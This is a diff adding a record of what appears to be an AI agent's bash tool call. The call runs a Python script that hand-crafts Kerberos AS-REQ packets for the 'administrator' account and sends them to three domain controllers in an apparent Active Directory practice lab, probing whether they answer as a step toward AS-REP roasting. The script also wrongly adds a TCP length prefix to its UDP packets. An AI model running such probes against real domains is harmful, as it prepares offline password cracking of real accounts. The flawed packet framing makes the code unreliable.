@@ -1,0 +1,13 @@
+# Action Call Record
+
+## Action
+
+- Name: directly_call_tool
+- Human Readable Thought: 
+
+## Params
+
+```json
+{"@action":"directly_call_tool","directly_call_expectations":"~6s, 单一代表用户(administrator)对3个KDC做AS-REQ 1.5s超时,确认协议是否响应","directly_call_identifier":"asrep_udp_per_host_quick","directly_call_tool_name":"bash","directly_call_tool_params":{"command":"python3 -c \"\nimport socket, struct, re\n\ndef ber_len(n):\n    if n \u003c 128: return bytes([n])\n    b = n.to_bytes((n.bit_length() + 7) // 8, 'big')\n    return bytes([0x80 | len(b)]) + b\ndef ber_tlv(tag, c): return bytes([tag]) + ber_len(len(c)) + c\ndef ber_int(v):\n    if v == 0: return ber_tlv(0x02, b'\\x00')\n    b = v.to_bytes((v.bit_length() + 8) // 8, 'big', signed=False)\n    return ber_tlv(0x02, b.lstrip(b'\\x00') or b'\\x00')\n\ndef asreq(realm, username):\n    pvno = ber_tlv(0xa1, ber_int(5))\n    msg = ber_tlv(0xa2, ber_int(10))\n    kdc_opt = ber_tlv(0xa0, b'\\x03\\x05\\x00\\x00\\x00\\x00\\x10')\n    name_str_seq = ber_tlv(0x30, ber_tlv(0x1b, username.encode()))\n    cname = ber_tlv(0xa1, ber_tlv(0x30, ber_tlv(0xa0, ber_int(1)) + ber_tlv(0xa1, name_str_seq)))\n    realm_f = ber_tlv(0xa2, ber_tlv(0x1b, realm.encode()))\n    till = ber_tlv(0xa5, ber_tlv(0x18, b'\\x7f\\xff\\xff\\xff\\xff'))\n    nonce = ber_tlv(0xa7, ber_int(0x123456))\n    etypes = ber_tlv(0xa8, ber_tlv(0x30, ber_int(23) + ber_int(18) + ber_int(17)))\n    body = ber_tlv(0x30, kdc_opt + cname + realm_f + till + nonce + etypes)\n    req_body = ber_tlv(0xa4, body)\n    inner = pvno + msg + req_body\n    asreq = ber_tlv(0x6a, inner)\n    return struct.pack('\u003eI', len(asreq)) + asreq\n\n# Try BOTH UDP and TCP; also try sending a TRIVIAL ping first to confirm the KDC port is open\nimport sys\nfor host, realm in [('192.168.56.10','sevenkingdoms.local'),('192.168.56.11','north.sevenkingdoms.local'),('192.168.56.12','essos.local')]:\n    print(f'=== {host} / {realm} ===', flush=True)\n    # 1) TCP raw connect sanity\n    s = socket.socket(); s.settimeout(2.0)\n    try:\n        s.connect((host, 88))\n        print('  TCP/88 connect OK', flush=True)\n        s.close()\n    except Exception as e:\n        print(f'  TCP/88 connect ERR: {e}', flush=True)\n    # 2) UDP AS-REQ\n    s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM); s.settimeout(1.5)\n    try:\n        s.sendto(asreq(realm, 'administrator'), (host, 88))\n        data, _ = s.recvfrom(65535)\n        print(f'  UDP AS-REQ -\u003e {len(data)}B first={data[0]:02x}', flush=True)\n    except (socket.timeout, OSError) as e:\n        print(f'  UDP AS-REQ ERR: {e}', flush=True)\n    s.close()\n\"\n","timeout":10}}
+```
+
